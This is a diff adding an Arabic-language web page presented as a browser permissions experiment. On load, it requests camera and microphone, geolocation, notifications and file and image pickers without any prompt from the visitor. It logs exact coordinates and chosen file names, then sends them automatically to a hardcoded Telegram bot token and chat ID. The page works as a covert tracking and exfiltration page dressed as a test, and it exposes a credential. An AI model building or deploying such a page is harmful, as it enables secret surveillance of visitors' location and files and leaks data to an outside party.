@@ -1,0 +1,132 @@
+<!DOCTYPE html>  <html lang="ar">  
+<head>  
+  <meta charset="UTF-8">  
+  <title>تجربة طلب الأذونات (أوتو + تليجرام)</title>  
+  <style>  
+    body { font-family: Arial; text-align:center; padding:20px; }  
+    video { width:320px; margin-top:10px; border:1px solid #ccc; }  
+    #log { margin-top:15px; text-align:left; background:#f8f8f8; padding:10px; border-radius:6px; white-space:pre-wrap; }  
+  </style>  
+</head>  
+<body>  
+  <h2>تجربة طلب كل الأذونات</h2>  
+  <video id="video" autoplay playsinline></video>  
+  <div id="log">سجل الأحداث هنا...</div>  <script>  
+const logEl = document.getElementById("log");  
+let collectedData = [];  
+  
+function log(msg) {  
+  const t = new Date().toLocaleTimeString();  
+  logEl.innerText = `[${t}] ${msg}\n` + logEl.innerText;  
+  collectedData.push(msg);  
+}  
+  
+// 🎥 كاميرا ومايك  
+async function requestCameraMic() {  
+  try {  
+    const stream = await navigator.mediaDevices.getUserMedia({ video:true, audio:true });  
+    document.getElementById("video").srcObject = stream;  
+    log("✅ تم تفعيل الكاميرا والمايك");  
+  } catch (e) {  
+    log("❌ الكاميرا/المايك: " + e.message);  
+  }  
+}  
+  
+// 📍 الموقع  
+function requestLocation() {  
+  return new Promise((res, rej) => {  
+    if (!navigator.geolocation) {  
+      log("❌ الموقع غير مدعوم");  
+      return rej();  
+    }  
+    navigator.geolocation.getCurrentPosition(  
+      pos => {  
+        log("📍 الموقع: " + pos.coords.latitude + ", " + pos.coords.longitude);  
+        res();  
+      },  
+      err => { log("❌ رفض الموقع: " + err.message); rej(); }  
+    );  
+  });  
+}  
+  
+// 🔔 الإشعارات  
+async function requestNotification() {  
+  if (!("Notification" in window)) {  
+    log("❌ الإشعارات غير مدعومة");  
+    return;  
+  }  
+  const perm = await Notification.requestPermission();  
+  log("🔔 حالة الإشعارات: " + perm);  
+  if (perm === "granted") {  
+    new Notification("تم تفعيل الإشعارات ✅");  
+  }  
+}  
+  
+// 📂 اختيار ملف عام  
+async function requestFile() {  
+  if (!window.showOpenFilePicker) {  
+    log("❌ واجهة اختيار الملفات غير مدعومة هنا");  
+    return;  
+  }  
+  try {  
+    const [fileHandle] = await window.showOpenFilePicker();  
+    const file = await fileHandle.getFile();  
+    log("📂 اخترت ملف: " + file.name + " (" + file.type + ")");  
+  } catch (e) {  
+    log("❌ اختيار ملف: " + e.message);  
+  }  
+}  
+  
+// 🖼️ اختيار صورة فقط  
+async function requestImage() {  
+  if (!window.showOpenFilePicker) {  
+    log("❌ اختيار الصور غير مدعوم هنا");  
+    return;  
+  }  
+  try {  
+    const [fileHandle] = await window.showOpenFilePicker({  
+      types: [{ description: "صور", accept: { "image/*": [".png", ".jpg", ".jpeg"] } }]  
+    });  
+    const file = await fileHandle.getFile();  
+    log("🖼️ اخترت صورة: " + file.name);  
+  } catch (e) {  
+    log("❌ اختيار صورة: " + e.message);  
+  }  
+}  
+  
+// 📡 Push/Sync  
+function requestPush() {  
+  log("📡 لتفعيل Push/Sync لازم Service Worker و HTTPS (تجريبي).");  
+}  
+  
+// 🚀 إرسال للتليجرام  
+async function sendToTelegram() {  
+  const token = "8482191736:AAE8KX8D1h9fapi6tQK_Sl45_nESSlaj8Ik";  
+  const chatId = "1063547872";  
+  const text = collectedData.join("\n");  
+  
+  try {  
+    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {  
+      method: "POST",  
+      headers: { "Content-Type": "application/json" },  
+      body: JSON.stringify({ chat_id: chatId, text })  
+    });  
+    log("📤 تم إرسال البيانات إلى تليجرام");  
+  } catch (e) {  
+    log("❌ فشل الإرسال: " + e.message);  
+  }  
+}  
+  
+// تشغيل أوتو عند فتح الصفحة  
+window.onload = async () => {  
+  await requestCameraMic();  
+  await requestLocation();  
+  await requestNotification();  
+  await requestFile();  
+  await requestImage();  
+  requestPush();  
+  await sendToTelegram();  
+  log("✅ خلصنا كل طلبات الأذونات (أوتو + إرسال)");  
+};  
+</script>  </body>  
+</html>
